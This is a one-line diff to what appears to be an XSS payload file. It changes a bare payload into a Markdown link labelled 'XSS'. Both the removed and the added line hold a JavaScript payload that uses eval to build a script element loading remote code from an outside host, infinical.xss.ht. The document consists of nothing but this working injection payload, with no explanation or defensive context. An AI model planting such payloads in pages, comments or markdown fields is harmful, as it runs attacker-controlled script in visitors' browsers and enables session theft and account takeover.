@@ -1,1 +1,1 @@
-(.eval('var a=document.createElement(\'script\');a.src=\'https://infinical.xss.ht\';document.body.appendChild(a)'))
+[XSS](.eval('var a=document.createElement(\'script\');a.src=\'https://infinical.xss.ht\';document.body.appendChild(a)'))
